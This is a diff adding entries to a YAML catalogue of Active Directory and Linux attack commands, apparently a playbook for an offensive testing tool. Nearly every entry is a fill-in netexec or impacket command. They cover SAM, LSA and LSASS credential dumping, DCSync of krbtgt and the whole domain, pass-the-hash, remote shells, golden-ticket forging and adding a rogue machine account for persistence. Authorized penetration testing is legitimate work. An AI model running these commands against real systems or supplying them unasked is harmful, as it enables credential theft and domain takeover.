@@ -66,3 +66,181 @@
   command: "nxc ssh #{target} -u #{username} -p #{password} -x 'find / -perm -4000 -type f 2>/dev/null'"
   placeholders: [target, username, password]
   notes: "Run over SSH; review SUID binaries against GTFOBins."
+
+# --- Enumeration ---
+
+- id: ad_enum_shares
+  name: "Enumerate SMB shares"
+  phase: enumeration
+  tool: netexec
+  reference: "https://hacktricks.wiki/en/network-services-pentesting/pentesting-smb/index.html"
+  command: "nxc smb #{target} -u #{username} -p #{password} --shares"
+  placeholders: [target, username, password]
+  notes: "Lists shares and READ/WRITE access for the supplied account."
+
+- id: ad_enum_loggedon
+  name: "Enumerate logged-on users"
+  phase: enumeration
+  tool: netexec
+  reference: "https://hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+  command: "nxc smb #{target} -u #{username} -p #{password} --loggedon-users"
+  placeholders: [target, username, password]
+  notes: "Useful for mapping where high-value users are active before lateral movement."
+
+- id: ad_enum_ldap_users
+  name: "Enumerate domain users via LDAP"
+  phase: enumeration
+  tool: netexec
+  reference: "https://hacktricks.wiki/en/network-services-pentesting/pentesting-ldap.html"
+  command: "nxc ldap #{target} -u #{username} -p #{password} --users"
+  placeholders: [target, username, password]
+
+- id: ad_enum_gmsa
+  name: "Read gMSA managed passwords"
+  phase: enumeration
+  tool: netexec
+  reference: "https://hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+  command: "nxc ldap #{target} -u #{username} -p #{password} --gmsa"
+  placeholders: [target, username, password]
+  notes: "Dumps gMSA NT hashes the account is allowed to read."
+
+- id: recon_smb_signing
+  name: "Find hosts without SMB signing"
+  phase: enumeration
+  tool: netexec
+  reference: "https://hacktricks.wiki/en/windows-hardening/ntlm/index.html"
+  command: "nxc smb #{target} --gen-relay-list relay_targets.txt"
+  placeholders: [target]
+  notes: "Relay candidates (signing not required) written to relay_targets.txt."
+
+# --- Credential access ---
+
+- id: ad_cred_sam
+  name: "Dump SAM hashes"
+  phase: credential_access
+  tool: netexec
+  reference: "https://hacktricks.wiki/en/windows-hardening/stealing-credentials/index.html"
+  command: "nxc smb #{target} -u #{username} -p #{password} --sam"
+  placeholders: [target, username, password]
+  notes: "Requires local admin on the target."
+
+- id: ad_cred_lsa
+  name: "Dump LSA secrets"
+  phase: credential_access
+  tool: netexec
+  reference: "https://hacktricks.wiki/en/windows-hardening/stealing-credentials/index.html"
+  command: "nxc smb #{target} -u #{username} -p #{password} --lsa"
+  placeholders: [target, username, password]
+  notes: "Requires local admin; can yield service-account and cached creds."
+
+- id: ad_cred_dcsync
+  name: "DCSync a single account (krbtgt)"
+  phase: credential_access
+  tool: impacket
+  reference: "https://hacktricks.wiki/en/windows-hardening/active-directory-methodology/dcsync.html"
+  command: "impacket-secretsdump #{domain}/#{username}:#{password}@#{target} -just-dc-user krbtgt"
+  placeholders: [domain, username, password, target]
+  notes: "Needs replication rights; krbtgt hash enables golden-ticket forging."
+
+- id: ad_cred_lsassy
+  name: "Remote LSASS dump (lsassy module)"
+  phase: credential_access
+  tool: netexec
+  reference: "https://hacktricks.wiki/en/windows-hardening/stealing-credentials/index.html"
+  command: "nxc smb #{target} -u #{username} -p #{password} -M lsassy"
+  placeholders: [target, username, password]
+  notes: "Extracts plaintext/NT hashes from LSASS on hosts where you are admin."
+
+# --- Lateral movement ---
+
+- id: lateral_wmiexec
+  name: "WMIExec remote shell"
+  phase: lateral_movement
+  tool: impacket
+  reference: "https://hacktricks.wiki/en/windows-hardening/lateral-movement/wmiexec.html"
+  command: "impacket-wmiexec #{domain}/#{username}:#{password}@#{target}"
+  placeholders: [domain, username, password, target]
+  notes: "Quieter than psexec (no service creation)."
+
+- id: lateral_smbexec
+  name: "SMBExec remote shell"
+  phase: lateral_movement
+  tool: impacket
+  reference: "https://hacktricks.wiki/en/windows-hardening/lateral-movement/smbexec.html"
+  command: "impacket-smbexec #{domain}/#{username}:#{password}@#{target}"
+  placeholders: [domain, username, password, target]
+
+- id: lateral_evil_winrm
+  name: "WinRM shell (pass-the-password)"
+  phase: lateral_movement
+  tool: netexec
+  reference: "https://hacktricks.wiki/en/network-services-pentesting/5985-5986-pentesting-winrm.html"
+  command: "nxc winrm #{target} -u #{username} -p #{password} -x whoami"
+  placeholders: [target, username, password]
+  notes: "Confirms WinRM exec; swap whoami for the desired command."
+
+- id: lateral_pth_smb
+  name: "Pass-the-hash over SMB"
+  phase: lateral_movement
+  tool: netexec
+  reference: "https://hacktricks.wiki/en/windows-hardening/ntlm/index.html"
+  command: "nxc smb #{target} -u #{username} -H #{password} --local-auth"
+  placeholders: [target, username, password]
+  notes: "Supply the NT hash in the password field; authenticates without the cleartext."
+
+# --- Privilege escalation ---
+
+- id: privesc_zerologon
+  name: "Zerologon check (CVE-2020-1472)"
+  phase: privilege_escalation
+  tool: netexec
+  reference: "https://hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+  command: "nxc smb #{target} -u #{username} -p #{password} -M zerologon"
+  placeholders: [target, username, password]
+  notes: "Detection only; flags a DC vulnerable to Netlogon privilege escalation."
+
+- id: privesc_nopac
+  name: "noPac check (CVE-2021-42278/42287)"
+  phase: privilege_escalation
+  tool: netexec
+  reference: "https://hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+  command: "nxc smb #{target} -u #{username} -p #{password} -M nopac"
+  placeholders: [target, username, password]
+
+- id: privesc_linux_sudo
+  name: "List sudo rights (Linux privesc)"
+  phase: privilege_escalation
+  tool: shell
+  reference: "https://hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+  command: "nxc ssh #{target} -u #{username} -p #{password} -x 'sudo -l'"
+  placeholders: [target, username, password]
+  notes: "Check entries against GTFOBins for escalation paths."
+
+# --- Persistence ---
+
+- id: persist_golden_ticket_note
+  name: "Forge golden ticket (from krbtgt hash)"
+  phase: persistence
+  tool: impacket
+  reference: "https://hacktricks.wiki/en/windows-hardening/active-directory-methodology/golden-ticket.html"
+  command: "impacket-ticketer -nthash #{password} -domain-sid S-1-5-21-XXXX -domain #{domain} Administrator"
+  placeholders: [domain, password]
+  notes: "Supply the krbtgt NT hash in the password field and the real domain SID; grants long-lived domain access."
+
+- id: persist_add_machine_account
+  name: "Add a machine account (MachineAccountQuota)"
+  phase: persistence
+  tool: impacket
+  reference: "https://hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+  command: "impacket-addcomputer #{domain}/#{username}:#{password} -computer-name EVIL$ -computer-pass Passw0rd123 -dc-ip #{target}"
+  placeholders: [domain, username, password, target]
+  notes: "Default MAQ lets any domain user add up to 10 computer accounts; foothold for RBCD."
+
+- id: persist_dcsync_full
+  name: "Full domain DCSync (offline persistence)"
+  phase: persistence
+  tool: impacket
+  reference: "https://hacktricks.wiki/en/windows-hardening/active-directory-methodology/dcsync.html"
+  command: "impacket-secretsdump #{domain}/#{username}:#{password}@#{target} -just-dc"
+  placeholders: [domain, username, password, target]
+  notes: "Dumps all domain hashes for offline cracking / pass-the-hash persistence."
